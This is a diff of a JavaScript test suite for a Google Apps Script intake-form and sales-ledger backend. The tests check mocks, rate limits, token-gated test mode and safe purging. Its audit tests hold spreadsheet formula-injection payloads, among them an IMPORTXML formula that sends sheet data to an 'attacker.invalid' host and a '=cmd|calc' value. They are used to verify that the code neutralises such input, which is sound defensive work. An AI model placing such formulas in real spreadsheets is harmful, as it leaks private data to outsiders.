@@ -4,14 +4,30 @@ import { readFileSync } from 'node:fs';
 import vm from 'node:vm';
 import assert from 'node:assert/strict';
 
+// 営業台帳を導入する前（PR #2 時点）の見出し。新しい定数からではなく、実物のコピーを固定値で持つ
+const LEGACY_CASE_HEADERS = ['受付日時', '案件番号', 'サービス', 'サービス区分', '会社名', 'ご担当者名', '電話番号', 'メールアドレス', '業種', '物件エリア', '物件住所', '物件・建物種別', '使用状況', '売却工程', '物件の状況', '緊急度', '普段の施工会社で対応できない理由', '希望時期', '相談の種類', '相談内容', '補足説明', '写真枚数', '写真フォルダ', '流入元', '入口コピー', '送信元ページ', '対応状況', '初回返信（first_reply_at）', '対応可否回答（feasibility_at）', '現調日確定（site_visit_scheduled_at）', '現調実施（site_visit_at）', '見積提出予定（quote_due_at）', '見積提出（quote_at）', '発注（ordered_at）', '着工（work_start_at）', '完了（completed_at）', '写真報告（report_at）', '見積金額', '成約', '成約金額', '粗利', '再依頼', 'メモ'];
+const LEGACY_PARTNER_HEADERS = ['受付日時', '受付番号', '会社名・屋号', 'ご担当者名', '電話番号', 'メールアドレス', '所在地', '対応できる作業', '保有している許可・資格', '対応可能なエリア', 'その他', '送信元ページ'];
 // opts.bare: 営業台帳を導入する前の既存台帳（案件・協力事業者だけ、古い見出し）を再現する
 export function makeEnv(opts = {}) {
+  // opts.mailFails: 通知メールの送信が例外になる（日次上限超過の再現）
   const props = { SHEET_ID: 'sheet1', PHOTO_FOLDER_ID: 'folder1', CASE_PREFIX: 'MAT', NOTIFY_EMAIL: 'desk@example.com' };
   const rows = { 案件: [], 協力事業者: [] };
   const hdr = {}; // シート名 -> 見出し行（無ければシートは存在しない）
   const trashed = [];
+  const formulas = []; // 数式として解釈された（= ' 付きでない）書き込み
+  // 実際の Sheets（USER_ENTERED 相当）に近づけた型変換：' 始まりは文字列、数字だけは数値（先頭の 0 が消える）、= + - @ 始まりは数式、日時らしい文字列は Date
+  const conv = (x) => {
+    if (typeof x !== 'string') return x;
+    if (x.startsWith("'")) return x.slice(1);
+    if (/^[+-]?\d+(\.\d+)?$/.test(x)) return Number(x);
+    if (/^[=+\-@]/.test(x)) { formulas.push(x); return { formula: x }; }
+    const dm = /^(\d{4})\/(\d{1,2})\/(\d{1,2})(?: (\d{1,2}):(\d{2}):(\d{2}))?$/.exec(x);
+    if (dm) return new Date(Date.UTC(+dm[1], dm[2] - 1, +dm[3], +(dm[4] || 0) - 9, +(dm[5] || 0), +(dm[6] || 0)));
+    return x;
+  };
   const mkSheet = (n) => ({
-    appendRow: (r) => { if (hdr[n] === undefined) hdr[n] = r.slice(); else rows[n].push(r); },
+    appendRow: (r) => { if (hdr[n] === undefined) hdr[n] = r.slice(); else rows[n].push(r.map(conv)); },
+    getLastRow: () => rows[n].length + 1,
     setFrozenRows() {},
     deleteRow: (r) => { rows[n].splice(r - 2, 1); },
     getLastColumn: () => (hdr[n] || []).length,
@@ -19,12 +35,20 @@ export function makeEnv(opts = {}) {
     getRange: (r, c, nr = 1, nc = 1) => ({
       getValues: () => [r === 1 ? hdr[n].slice(c - 1, c - 1 + nc) : rows[n][r - 2].slice(c - 1, c - 1 + nc)],
       setValues: (v) => { if (r === 1) v[0].forEach((x, i) => { hdr[n][c - 1 + i] = x; }); },
-      setValue: (x) => { if (r === 1) hdr[n][c - 1] = x; else { while (rows[n][r - 2].length < c) rows[n][r - 2].push(''); rows[n][r - 2][c - 1] = x; } },
+      setValue: (x) => { if (r === 1) hdr[n][c - 1] = x; else { while (rows[n][r - 2].length < c) rows[n][r - 2].push(''); rows[n][r - 2][c - 1] = conv(x); } },
       setDataValidation() {},
     }),
   });
   const files = [];
   const mails = [];
+  const cache = {};
+  const folderParent = {};
+  const mkFolder = (id) => ({
+    getId: () => id, getName: () => id,
+    createFolder: (name) => { folderParent[name] = id; return { ...mkFolder(name), createFile: (blob) => files.push({ folder: name, ...blob }), getUrl: () => 'https://drive.example/folders/' + name }; },
+    setTrashed: () => trashed.push(id),
+    getParents: () => { const pid = id === 'folder1' ? 'drive-root' : (folderParent[id] || 'someone-elses-folder'); let used = false; return { hasNext: () => !used, next: () => { used = true; return mkFolder(pid); } }; },
+  });
   let locked = false;
   const env = {
     console: { error: () => {}, log: console.log },
@@ -36,27 +60,29 @@ export function makeEnv(opts = {}) {
         const p = (n) => String(n).padStart(2, '0');
         return f.replace('yyyy', j.getUTCFullYear()).replace('MM', p(j.getUTCMonth() + 1)).replace('dd', p(j.getUTCDate())).replace('HH', p(j.getUTCHours())).replace('mm', p(j.getUTCMinutes())).replace('ss', p(j.getUTCSeconds()));
       },
-      base64Decode: (b) => Buffer.from(b, 'base64'),
+      base64Decode: (b) => { if (!/^[A-Za-z0-9+/=\s]+$/.test(b)) throw new Error('Invalid base64'); return Buffer.from(b, 'base64'); },
       newBlob: (bytes, type, name) => ({ bytes, type, name }),
     },
     SpreadsheetApp: {
       openById: (id) => { assert.equal(id, 'sheet1'); return { getSheetByName: (n) => (hdr[n] !== undefined ? mkSheet(n) : null), insertSheet: (n) => { rows[n] = []; return mkSheet(n); } }; },
       newDataValidation: () => ({ requireValueInList() { return this; }, build() { return {}; } }),
     },
-    DriveApp: { getFolderById: (id) => ({ createFolder: (name) => ({ createFile: (blob) => files.push({ folder: name, ...blob }), getUrl: () => 'https://drive.example/folders/' + name }), setTrashed: () => trashed.push(id) }) },
-    MailApp: { sendEmail: (m) => mails.push(m) },
+    // フォルダは ID=名前で扱う。createFolder したものは親が作成元。親が分からない ID（設定した写真フォルダの外）は別の親を持つ
+    DriveApp: { getFolderById: (id) => mkFolder(id) },
+    MailApp: { sendEmail: (m) => { if (opts.mailFails) throw new Error('Service invoked too many times for one day: email'); mails.push(m); } },
+    CacheService: { getScriptCache: () => ({ get: (k) => (k in cache ? cache[k] : null), put: (k, v) => { cache[k] = String(v); } }) },
     ContentService: { MimeType: { JSON: 'json' }, createTextOutput: (t) => ({ text: t, setMimeType() { return this; } }) },
   };
   vm.createContext(env);
   vm.runInContext(readFileSync(new URL('../backend/google-apps-script/Code.gs', import.meta.url), 'utf8'), env);
   // 営業台帳導入後の状態（既定）か、導入前の古い台帳（bare）かを用意する
-  hdr['案件'] = opts.bare ? env.CASE_HEADERS.slice(0, -4) : env.CASE_HEADERS.slice();
-  hdr['協力事業者'] = opts.bare ? env.PARTNER_HEADERS.slice(0, -1) : env.PARTNER_HEADERS.slice();
+  hdr['案件'] = opts.bare ? LEGACY_CASE_HEADERS.slice() : env.CASE_HEADERS.slice();
+  hdr['協力事業者'] = opts.bare ? LEGACY_PARTNER_HEADERS.slice() : env.PARTNER_HEADERS.slice();
   if (!opts.bare) { rows['法人'] = []; rows['営業活動'] = []; rows['報酬台帳'] = []; hdr['法人'] = env.COMPANY_HEADERS.slice(); hdr['営業活動'] = env.ACTIVITY_HEADERS.slice(); hdr['報酬台帳'] = env.FEE_HEADERS.slice(); }
   const post = (obj) => JSON.parse(env.doPost({ postData: { contents: JSON.stringify(obj) } }).text);
   // 台帳の列は位置ではなく列名で参照する（列の追加に強くするため）
   const col = (row, header) => row[env.CASE_HEADERS.indexOf(header)];
-  return { env, post, rows, files, mails, props, col, hdr, trashed };
+  return { env, post, rows, files, mails, props, col, hdr, trashed, formulas, cache, folderParent };
 }
 
 if (process.argv[1] === new URL(import.meta.url).pathname) runTests();
@@ -146,6 +172,8 @@ t('broken JSON returns an error, not an exception', () => {
 
 // ---------- 営業台帳（法人・営業活動・報酬台帳・案件の連携）----------
 // 架空のデータだけを使う（実在の会社・個人は入れない）
+// 実際の Sheets は日時らしい文字列を日時セルにする（モックも Date を返す）。比較は元の書式の文字列に戻して行う
+const sheetStr = (v) => { if (!(v instanceof Date)) return v; const j = new Date(v.getTime() + 9 * 3600e3), p = (n) => String(n).padStart(2, '0'); const d = `${j.getUTCFullYear()}/${p(j.getUTCMonth() + 1)}/${p(j.getUTCDate())}`; return j.getUTCHours() + j.getUTCMinutes() + j.getUTCSeconds() === 0 ? d : `${d} ${p(j.getUTCHours())}:${p(j.getUTCMinutes())}:${p(j.getUTCSeconds())}`; };
 const J = (v) => JSON.parse(JSON.stringify(v)); // vm 内で作られた値をテスト側の値にそろえる
 const fresh = () => makeEnv();
 const csvA = '法人名,業種区分,所在地(市町),所在地(公開住所),公式URL,公開連絡先(問合せフォームURL/代表電話/メール),営業受付条件,事業内容(要約・管理戸数等は出典に記載がある場合のみ),賃貸管理業者登録番号(出典にある場合のみ),法人番号(確認できた場合のみ),取得元URL,取得日,検証状態(VERIFIED_OFFICIAL/VERIFIED_REGISTRY/PARTIAL),除外,備考\n';
@@ -253,33 +281,45 @@ t('outbound activity requires an approver; inbound does not; IDs are sequential'
   const ok = J(env.recordActivity_({ ...a, 承認者: '承認者B' }));
   assert.deepEqual(ok, { ok: true, id: 'A-00001' });
   const row = rows['営業活動'][0];
-  assert.equal(row[env.ACTIVITY_HEADERS.indexOf('承認者')], '承認者B'); assert.match(row[env.ACTIVITY_HEADERS.indexOf('承認日時')], /^\d{4}\/\d\d\/\d\d /);
+  assert.equal(row[env.ACTIVITY_HEADERS.indexOf('承認者')], '承認者B'); assert.match(sheetStr(row[env.ACTIVITY_HEADERS.indexOf('承認日時')]), /^\d{4}\/\d\d\/\d\d /);
   assert.equal(env.recordActivity_({ ...a, inbound: true, 内容要約: '先方からの返信' }).id, 'A-00002');
   assert.deepEqual(J(env.recordActivity_({ ...a, 手段: 'FAX', 承認者: 'B' }).fields), ['手段']);
   assert.deepEqual(J(env.recordActivity_({ ...a, 法人ID: 'C-0099', 承認者: 'B' }).fields), ['法人ID']);
   // 台帳連動：最終接触日と営業段階
   env.recordActivityAndUpdateCompany_({ ...a, 承認者: 'B', 次回行動: '電話', 次回行動日: '2027/02/01' });
   assert.equal(rows['法人'][0][env.COMPANY_HEADERS.indexOf('営業段階')], '接触済み');
-  assert.equal(rows['法人'][0][env.COMPANY_HEADERS.indexOf('次回行動日')], '2027/02/01');
+  assert.equal(sheetStr(rows['法人'][0][env.COMPANY_HEADERS.indexOf('次回行動日')]), '2027/02/01');
 });
-t('ref=C-xxxx on doPost links 法人ID into the case row (only for an existing company)', () => {
+t('ref=C-xxxx is only a candidate: 法人ID(候補・要確認) + メモ, never 法人ID, never changes the company', () => {
   const { env, post, rows, col } = fresh();
   env.addCompany_({ 法人名: 'テスト不動産株式会社' });
   const entry = 'utm_source=sales&utm_medium=email&utm_campaign=2027q1&ref=C-0001 | landing=/repair/ | referrer=https://example.com/';
   const r = post({ ...base, business_line: 'repair_desk', entry, offer: 'first' });
   assert.equal(r.ok, true);
   const row = rows['案件'][0];
-  assert.equal(col(row, '法人ID'), 'C-0001'); assert.equal(col(row, '営業経路'), 'utm_source=sales&utm_medium=email&utm_campaign=2027q1&ref=C-0001');
+  assert.equal(col(row, '法人ID'), ''); assert.equal(col(row, '法人ID(候補・要確認)'), 'C-0001'); assert.match(col(row, 'メモ'), /ref一致：要確認/);
+  assert.equal(col(row, '営業経路'), 'utm_source=sales&utm_medium=email&utm_campaign=2027q1&ref=C-0001');
   assert.equal(col(row, '営業段階'), '案件相談'); assert.equal(col(row, '施工パートナーID'), '');
   assert.equal(col(row, '流入元'), entry);
-  assert.equal(rows['法人'][0][env.COMPANY_HEADERS.indexOf('営業段階')], '案件相談');
-  post({ ...base, entry: 'ref=C-0042' });                       // 存在しない法人ID：リンクしない（経路は残す）
-  assert.equal(col(rows['案件'][1], '法人ID'), ''); assert.equal(col(rows['案件'][1], '営業経路'), 'ref=C-0042');
+  assert.equal(rows['法人'][0][env.COMPANY_HEADERS.indexOf('営業段階')], '未接触');           // 法人の状態は動かさない
+  post({ ...base, entry: 'ref=C-0042' });                       // 存在しない法人ID：候補にしない（経路は残す）
+  assert.equal(col(rows['案件'][1], '法人ID(候補・要確認)'), ''); assert.equal(col(rows['案件'][1], '営業経路'), 'ref=C-0042'); assert.equal(col(rows['案件'][1], 'メモ'), '');
   post({ ...base, entry: 'utm_source=sales&ref=テスト' });       // パターン外
-  assert.equal(col(rows['案件'][2], '法人ID'), '');
+  assert.equal(col(rows['案件'][2], '法人ID(候補・要確認)'), '');
   post({ ...base });                                           // 流入元なし
   assert.equal(col(rows['案件'][3], '営業経路'), '');
   assert.deepEqual(J(env.deriveSalesRoute_({ entry: 'utm_source=email&utm_campaign=x | landing=/' })), { text: 'utm_source=email&utm_campaign=x', ref: '' });
+  assert.equal(env.markCompanyConsulted_, undefined);          // 営業段階の自動変更は無い
+});
+t('ref is read only from the site\'s own entry: top-level ref and an external referrer\'s ref= are ignored', () => {
+  const { env, post, rows, col } = fresh();
+  env.addCompany_({ 法人名: 'テスト不動産株式会社' });
+  post({ ...base, ref: 'C-0001' });
+  post({ ...base, entry: 'utm_source=x | landing=/ | referrer=https://ext.invalid/?a=1&ref=C-0001' });
+  post({ ...base, entry: '(パラメータなし) | landing=/ | ref=C-0001' });
+  for (const r of rows['案件']) { assert.equal(col(r, '法人ID(候補・要確認)'), ''); assert.equal(col(r, '法人ID'), ''); assert.ok(!/ref=/.test(col(r, '営業経路'))); assert.equal(col(r, 'メモ'), ''); }
+  assert.deepEqual(J(env.deriveSalesRoute_({ ref: 'C-0001', entry: 'x | referrer=https://e.invalid/?ref=C-0001' })), { text: '', ref: '' });
+  assert.equal(rows['法人'][0][env.COMPANY_HEADERS.indexOf('営業段階')], '未接触');
 });
 t('doPost never returns company / fee / activity data and has no read route', () => {
   const { env, post, rows } = fresh();
@@ -304,15 +344,16 @@ t('setupSales is idempotent and upgrades a legacy ledger without touching existi
   assert.equal(hdr['法人'], undefined);
   env.setupSales(); env.setupSales();
   assert.deepEqual(hdr['案件'].slice(0, legacy.length), legacy);
-  assert.deepEqual(hdr['案件'], env.CASE_HEADERS);
+  assert.deepEqual(hdr['案件'], J(env.CASE_HEADERS)); assert.equal(hdr['案件'].length, env.CASE_HEADERS.length);
   assert.deepEqual(hdr['法人'], env.COMPANY_HEADERS); assert.deepEqual(hdr['営業活動'], env.ACTIVITY_HEADERS); assert.deepEqual(hdr['報酬台帳'], env.FEE_HEADERS);
-  assert.equal(hdr['協力事業者'].at(-1), '状態');
+  assert.equal(hdr['協力事業者'].at(-1), '状態'); assert.deepEqual(hdr['協力事業者'], J(env.PARTNER_HEADERS));
   assert.equal(props.FEE_RATE, undefined);                     // 報酬率は勝手に設定しない
 });
 t('CASE_HEADERS: new columns are appended at the END; sales stages cover the full pipeline', () => {
   const { env } = fresh();
-  assert.deepEqual(J(env.CASE_HEADERS.slice(-4)), ['法人ID', '施工パートナーID', '営業段階', '営業経路']);
-  assert.equal(env.CASE_HEADERS.indexOf('対応状況'), 26); assert.equal(env.CASE_HEADERS[env.CASE_HEADERS.length - 5], 'メモ');
+  assert.deepEqual(J(env.CASE_HEADERS.slice(-5)), ['法人ID', '施工パートナーID', '営業段階', '営業経路', '法人ID(候補・要確認)']);
+  assert.deepEqual(J(env.CASE_HEADERS.slice(0, LEGACY_CASE_HEADERS.length)), LEGACY_CASE_HEADERS);        // 旧見出し（実物）は先頭に完全一致
+  assert.equal(env.CASE_HEADERS.indexOf('対応状況'), 26); assert.equal(env.CASE_HEADERS[env.CASE_HEADERS.length - 6], 'メモ');
   assert.deepEqual(J(env.SALES_CASE_STAGES), ['案件相談', '施工側確認', '現地調査', '見積提出', '成約', '施工完了', '報酬請求', '報酬入金', '失注']);
   for (const k of Object.keys(env.STAGE_MAP)) { assert.ok(env.CASE_STAGES.includes(k), k); assert.ok(env.SALES_CASE_STAGES.includes(env.STAGE_MAP[k]), k); }
   assert.deepEqual(J(env.PARTNER_STATUSES), ['INTERVIEW_PENDING', 'YELLOW', 'GREEN', 'RED', 'TEST_READY']);
@@ -339,18 +380,21 @@ t('purgeOldPhotos_ is a dry run by default; only closed, old cases are trashed w
   assert.match(rows['案件'][0][h.indexOf('写真フォルダ')], /^\(削除済み/);
   assert.equal(J(env.purgeOldPhotos_(24, false)).count, 0);
 });
-t('test submissions (test:true or 【テスト】 company) get TEST- numbers, 見送り・失注, E2E memo, [TEST] subject; real numbering does not move', () => {
-  const { env, post, rows, files, mails, props, col } = fresh();
+// テストモードは「test:true かつ e2e_token がスクリプト プロパティ E2E_TOKEN と一致」のときだけ有効。E2E_TOKEN が未設定なら無効
+const TK = 'e2e-secret-token-123';
+const withToken = (o = {}) => { const e = fresh(); e.props.E2E_TOKEN = TK; return e; };
+t('test submissions (test:true + matching e2e_token) get TEST- numbers, 見送り・失注, E2E memo, [TEST] subject; real numbering does not move', () => {
+  const { env, post, rows, files, mails, props, col } = withToken();
   const a = post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
   assert.match(a.caseId, /^MAT-\d{8}-001$/);
-  const t1 = post({ ...base, test: true, business_line: 'repair_desk', entry: 'utm_source=sales&ref=C-TEST', photos: [{ name: 'a.jpg', dataUrl: png }] });
+  const t1 = post({ ...base, test: true, e2e_token: TK, business_line: 'repair_desk', entry: 'utm_source=sales&ref=C-TEST', photos: [{ name: 'a.jpg', dataUrl: png }] });
   assert.match(t1.caseId, /^TEST-MAT-\d{8}-001$/);
-  const t2 = post({ ...base, company: '【テスト】松山管理' });
+  const t2 = post({ ...base, test: true, e2e_token: TK, company: '【テスト】松山管理' });
   assert.match(t2.caseId, /^TEST-MAT-\d{8}-002$/);
   const b = post({ ...base });
   assert.match(b.caseId, /^MAT-\d{8}-002$/);                       // 本番の連番は TEST で進まない
   const rt = rows['案件'][1];
-  assert.equal(col(rt, '案件番号'), t1.caseId); assert.equal(col(rt, '対応状況'), '見送り・失注'); assert.equal(col(rt, 'メモ'), 'E2E テスト');
+  assert.equal(col(rt, '案件番号'), t1.caseId); assert.equal(col(rt, '対応状況'), '見送り・失注'); assert.equal(col(rt, 'メモ'), 'E2E テスト'); assert.equal(col(rt, '営業段階'), '失注');
   assert.equal(col(rt, '営業経路'), 'utm_source=sales&ref=C-TEST'); assert.equal(col(rt, 'サービス区分'), 'repair_desk'); assert.equal(col(rt, '写真枚数'), 1);
   assert.equal(col(rows['案件'][0], '対応状況'), '案件受付'); assert.equal(col(rows['案件'][0], 'メモ'), '');
   assert.equal(files.length, 2); assert.equal(files[1].folder, t1.caseId);             // 写真は TEST 案件でも保存する
@@ -358,26 +402,41 @@ t('test submissions (test:true or 【テスト】 company) get TEST- numbers, �
   assert.ok(!/^\[TEST\]/.test(mails[0].subject) && !/^\[TEST\]/.test(mails[3].subject));
   assert.ok(Object.keys(props).includes('SEQ_TEST-MAT_' + t1.caseId.split('-')[2]));
 });
-t('test flag must be strictly true; a string "true" or a company merely containing テスト is a real case', () => {
-  const { post, rows, col } = fresh();
-  assert.match(post({ ...base, test: 'true' }).caseId, /^MAT-/);
-  assert.match(post({ ...base, test: 1 }).caseId, /^MAT-/);
-  assert.match(post({ ...base, company: 'テスト不動産' }).caseId, /^MAT-/);
-  assert.equal(col(rows['案件'][0], '対応状況'), '案件受付');
+t('test mode is OFF when E2E_TOKEN is unset (default), even if test:true and a token are sent', () => {
+  const { post, rows, col, props } = fresh();
+  assert.equal(props.E2E_TOKEN, undefined);
+  for (const tok of [TK, '', undefined, null, 1]) assert.match(post({ ...base, test: true, e2e_token: tok }).caseId, /^MAT-/);
+  assert.ok(rows['案件'].every((r) => col(r, '対応状況') === '案件受付' && !/E2E テスト/.test(col(r, 'メモ'))));
+  assert.match(col(rows['案件'][0], 'メモ'), /test フラグ/);
 });
-t('a test case with ref=C-xxxx does not link or advance the real company', () => {
-  const { env, post, rows, col } = fresh();
+t('wrong token, missing token, string "true", or a 【テスト】 company alone are all processed as REAL cases, with a memo flag where relevant', () => {
+  const { post, rows, col, mails } = withToken();
+  assert.match(post({ ...base, test: true, e2e_token: 'wrong' }).caseId, /^MAT-/);
+  assert.match(post({ ...base, test: true }).caseId, /^MAT-/);
+  assert.match(post({ ...base, test: 'true', e2e_token: TK }).caseId, /^MAT-/);
+  assert.match(post({ ...base, test: 1, e2e_token: TK }).caseId, /^MAT-/);
+  assert.match(post({ ...base, e2e_token: TK }).caseId, /^MAT-/);                                  // test が無ければトークンだけでは無効
+  assert.match(post({ ...base, company: '【テスト】松山管理' }).caseId, /^MAT-/);
+  assert.match(post({ ...base, company: 'テスト不動産' }).caseId, /^MAT-/);
+  assert.match(col(rows['案件'][0], 'メモ'), /test フラグ/);
+  assert.match(col(rows['案件'][5], 'メモ'), /【テスト】.*通常の案件/);
+  assert.equal(col(rows['案件'][6], 'メモ'), '');
+  assert.ok(rows['案件'].every((r) => col(r, '対応状況') === '案件受付' && !/^TEST-/.test(col(r, '案件番号'))));
+  assert.ok(mails.every((m) => !/^\[TEST\]/.test(m.subject)));
+});
+t('a test case with ref=C-xxxx does not become a candidate and does not touch the company', () => {
+  const { env, post, rows, col } = withToken();
   env.addCompany_({ 法人名: 'テスト不動産株式会社' });
-  post({ ...base, test: true, entry: 'utm_source=sales&ref=C-0001' });
-  assert.equal(col(rows['案件'][0], '法人ID'), ''); assert.equal(col(rows['案件'][0], '営業経路'), 'utm_source=sales&ref=C-0001');
+  post({ ...base, test: true, e2e_token: TK, entry: 'utm_source=sales&ref=C-0001' });
+  assert.equal(col(rows['案件'][0], '法人ID'), ''); assert.equal(col(rows['案件'][0], '法人ID(候補・要確認)'), ''); assert.equal(col(rows['案件'][0], '営業経路'), 'utm_source=sales&ref=C-0001');
   assert.equal(rows['法人'][0][env.COMPANY_HEADERS.indexOf('営業段階')], '未接触');
 });
-t('purgeTestCases_ is a dry run by default; removes only TEST- rows (bottom-up) and trashes their photo folders', () => {
-  const { env, post, rows, trashed } = fresh();
+t('purgeTestCases_ is a dry run by default; removes only TEST- rows whose メモ has E2E テスト (bottom-up) and trashes their photo folders', () => {
+  const { env, post, rows, trashed } = withToken();
   post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
-  post({ ...base, test: true, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  post({ ...base, test: true, e2e_token: TK, photos: [{ name: 'a.jpg', dataUrl: png }] });
   post({ ...base });
-  post({ ...base, test: true });
+  post({ ...base, test: true, e2e_token: TK });
   const keep = rows['案件'].filter((r) => !/^TEST-/.test(r[1])).map((r) => r[1]);
   const dry = J(env.purgeTestCases_());
   assert.equal(dry.dryRun, true); assert.equal(dry.count, 2); assert.equal(rows['案件'].length, 4); assert.equal(trashed.length, 0);
@@ -387,6 +446,211 @@ t('purgeTestCases_ is a dry run by default; removes only TEST- rows (bottom-up) 
   assert.deepEqual(rows['案件'].map((r) => r[1]), keep);
   assert.equal(trashed.length, 1);                              // 写真つきの TEST 案件1件のフォルダだけ
   assert.equal(J(env.purgeTestCases_(false)).count, 0);
+});
+t('purgeTestCases_ never deletes a TEST- row without the E2E テスト memo, and does not trash a folder outside PHOTO_FOLDER_ID', () => {
+  const { env, post, rows, trashed, folderParent } = withToken();
+  const x = post({ ...base, test: true, e2e_token: TK, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  const y = post({ ...base, test: true, e2e_token: TK, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  const h = env.CASE_HEADERS;
+  rows['案件'][0][h.indexOf('メモ')] = '人が書いたメモ';            // メモに E2E テストが無い → 対象外
+  folderParent[y.caseId] = 'unrelated-folder';                    // 設定した写真フォルダの配下ではない → 行は消すがフォルダは触らない
+  const dry = J(env.purgeTestCases_());
+  assert.equal(dry.count, 1); assert.deepEqual(dry.skipped, [x.caseId]);
+  const real = J(env.purgeTestCases_(false));
+  assert.equal(real.count, 1); assert.equal(rows['案件'].length, 1); assert.equal(rows['案件'][0][1], x.caseId);
+  assert.equal(trashed.length, 0);
+});
+
+// ---------- 監査対応（H-01 / M-03〜M-08・LOW） ----------
+t('H-01 cell_: =, +, -, @, tab, CR prefixed with an apostrophe; leading-zero digits too; other values untouched', () => {
+  const { env } = fresh();
+  for (const v of ['=1+1', '+cmd', '-1+2', '@SUM(1)', '\tx', '\rx', '=IMPORTXML("https://a.invalid","//a")']) assert.equal(env.cell_(v), "'" + v);
+  for (const v of ['0899123456', '0123', '00']) assert.equal(env.cell_(v), "'" + v);
+  for (const v of ['普通の文字', 'a=b', '', '123', "'=x", 5, 0, null, undefined]) assert.equal(env.cell_(v), v);
+});
+t('H-01 public input and CSV import never become formulas in any sheet', () => {
+  const { env, post, rows, formulas, col } = fresh();
+  const evil = '=IMPORTXML("https://attacker.invalid/?q="&法人!B2,"//a")';
+  const r = post({ ...base, company: evil, name: '@SUM(1)', note: '+cmd', entry: '=HYPERLINK("x")', page: '-1+2', email: '=a@b.jp', area: '=松山', services: ['=x'], address: '\t=x', business_line: 'repair_desk' });
+  assert.equal(r.ok, true);
+  const row = rows['案件'][0];
+  assert.equal(col(row, '会社名'), evil); assert.equal(col(row, 'ご担当者名'), '@SUM(1)'); assert.equal(col(row, '流入元'), '=HYPERLINK("x")'); assert.equal(col(row, '補足説明'), '+cmd');
+  post({ formType: 'partner', p_company: '=cmd|calc', p_name: '@x', p_tel: '+819011112222', p_email: '=a@b.jp', p_trades: ['=x'], p_note: '-1' });
+  env.importCompaniesFromCsv_(csvA + '=1+1,不動産,松山市,,https://example.com/x,,,,,,,,,,@備考\n');
+  env.addCompany_({ 法人名: '+bad' }); env.updateCompany_('C-0002', { メモ: '=2+2' });
+  env.createFee_ && (env.props_().setProperty('FEE_RATE', '0.1'), env.createFee_({ 案件ID: '=A1', 成約金額: 1000000, 根拠: '=x' }));
+  assert.deepEqual(formulas, []);
+  assert.equal(rows['法人'][0][env.COMPANY_HEADERS.indexOf('法人名')], '=1+1');       // 文字列として保存される（' は Sheets が取り除く）
+  assert.equal(rows['協力事業者'][0][env.PARTNER_HEADERS.indexOf('会社名・屋号')], '=cmd|calc');
+  assert.equal(rows['協力事業者'][0][env.PARTNER_HEADERS.indexOf('電話番号')], '+819011112222');
+  assert.equal(rows['報酬台帳'][0][env.FEE_HEADERS.indexOf('案件ID')], '=A1');
+  assert.equal(rows['法人'][1][env.COMPANY_HEADERS.indexOf('メモ')], '=2+2');
+});
+t('mock behaves like Sheets: an unprefixed formula is flagged, digit strings become numbers, date strings become Date', () => {
+  const { env, formulas } = fresh();
+  const sheet = env.SpreadsheetApp.openById('sheet1').getSheetByName('案件');
+  sheet.appendRow(['=1+1', '0899', '123', "'0899", '2026/12/12 10:00:00']);
+  assert.deepEqual(formulas, ['=1+1']);
+  const row = env.SpreadsheetApp.openById('sheet1').getSheetByName('案件').getDataRange().getValues().at(-1);
+  assert.equal(row[1], 899); assert.equal(row[2], 123); assert.equal(row[3], '0899'); assert.ok(row[4] instanceof Date);
+});
+t('M-06 phone numbers (and leading-zero digit strings) keep their leading 0 as text', () => {
+  const { env, post, rows, col } = fresh();
+  post({ ...base, tel: '0000000000' });
+  assert.strictEqual(col(rows['案件'][0], '電話番号'), '0000000000');
+  post({ formType: 'partner', p_company: 'x', p_name: 'y', p_tel: '0899000000', p_email: 'a@example.com', p_trades: ['草刈り・外回り'] });
+  assert.strictEqual(rows['協力事業者'][0][env.PARTNER_HEADERS.indexOf('電話番号')], '0899000000');
+  env.addCompany_({ 法人名: '法人番号テスト', 法人番号: '0123456789012' });
+  assert.strictEqual(rows['法人'][0][env.COMPANY_HEADERS.indexOf('法人番号')], '0123456789012');
+  assert.ok(rows['案件'][0].some((v) => v instanceof Date));                                    // 受付日時は日時セルになる（購読側は Date を扱う）
+});
+t('M-03 a notification failure does not fail the submission: row and photos are kept, メモ gets 通知失敗', () => {
+  const { post, rows, files, col, mails } = makeEnv({ mailFails: true });
+  const r = post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  assert.equal(r.ok, true); assert.match(r.caseId, /^MAT-/);
+  assert.equal(rows['案件'].length, 1); assert.equal(files.length, 1); assert.equal(mails.length, 0);
+  assert.match(col(rows['案件'][0], 'メモ'), /通知失敗/);
+  const p = post({ formType: 'partner', p_company: 'x', p_name: 'y', p_tel: '0899000000', p_email: 'a@example.com', p_trades: ['草刈り・外回り'] });
+  assert.equal(p.ok, true); assert.equal(rows['協力事業者'].length, 1);
+});
+t('M-03 rate limit: more than RATE_LIMIT_PER_10MIN submissions in 10 minutes get a polite error and write nothing', () => {
+  const { env, post, rows, files, mails, props } = fresh();
+  props.RATE_LIMIT_PER_10MIN = '3';
+  for (let i = 0; i < 3; i++) assert.equal(post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] }).ok, true);
+  const r = post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  assert.deepEqual(r, { ok: false, error: 'busy' });
+  assert.equal(rows['案件'].length, 3); assert.equal(files.length, 3); assert.equal(mails.length, 3);
+  assert.equal(post({ formType: 'partner', p_company: 'x', p_name: 'y', p_tel: '0899000000', p_email: 'a@example.com', p_trades: ['草刈り・外回り'] }).error, 'busy');
+  assert.equal(rows['協力事業者'].length, 0);
+  assert.equal(post({ ...base, tel: '', email: '' }).error, 'invalid');                   // 入力エラーは数えない・書かない
+  const next = new Date(Date.now() + 11 * 60000);                                            // 10分たてば再び受け付ける
+  assert.equal(JSON.parse(env.handleCase_ ? JSON.stringify(env.handleCase_(base, next)) : '{}').ok, true);
+});
+t('M-03 default rate limit is 30 per 10 minutes; an invalid limit falls back to 30', () => {
+  const { post, props } = fresh();
+  props.RATE_LIMIT_PER_10MIN = 'abc';
+  let okCount = 0;
+  for (let i = 0; i < 32; i++) if (post({ ...base }).ok) okCount++;
+  assert.equal(okCount, 30);
+});
+t('M-04 purgeOldPhotos_ handles Date cells (what real Sheets returns) as well as strings', () => {
+  const { env, post, rows, trashed } = fresh();
+  post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  post({ ...base, photos: [{ name: 'a.jpg', dataUrl: png }] });
+  const h = env.CASE_HEADERS;
